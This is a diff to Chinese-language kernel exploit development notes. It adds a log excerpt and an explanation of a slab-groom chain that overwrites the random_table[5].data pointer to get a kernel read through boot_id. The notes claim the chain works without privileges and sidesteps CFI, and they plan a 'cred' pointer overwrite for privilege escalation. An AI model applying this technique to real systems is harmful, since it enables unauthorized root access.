@@ -418,6 +418,28 @@ bash work/diag/georun4.sh geo4-r1     # exploit/build/geo_probe3
 这属于既有的 1/2~1/3 概率问题，不是 groom 的问题。
 
 
+---
+
+## 九·三补、无 `shrink` 的全链：groom → 指针写 → 内核读（`work/logs/gl-ns-r22.log`）
+
+```
+[reclaim] DIAG after target emptied (tight): total=1584 slabs=44 partial=13
+[gl] boot_id(before) = d3183704-5062-4b41-bbbe-bcfd196c03cd
+[gl] write stage rc=0
+[gl] boot_id(after)  = 00000000-0000-0000-b8e7-068c88ffffff
+[gl] RESULT: oracle mode, escalation skipped
+```
+
+- 前半段：目标 slab 被 `discard_slab()`（`slabs 45→44`），**没有调用 `shrink`**；
+- 后半段：`*(&random_table[5].data) = empty_zero_page` 生效，`boot_id` 读出
+  16 字节 = `*(empty_zero_page)`（前 8 字节全零）+ 附带写落到
+  `random_table+0x148` 之后的位置（后 8 字节）。
+- 全链只写数据指针，**没有任何间接调用**，因此与 `CONFIG_CFI_CLANG` 无关。
+
+这一跑同时验证了 (a) 无特权 groom 与 (c) CFI 无关两项；剩下的是把读 oracle
+换成两次 `cred` 指针写（同一原语、同一路径），以及真机侧缺的地址来源。
+
+
 ## 十、内核确实解引用了我们填的指针（三次对照）
 
 同一程序、同一偏移、同一时序，**只改 `waiter->lock` 的 8 个字节**：
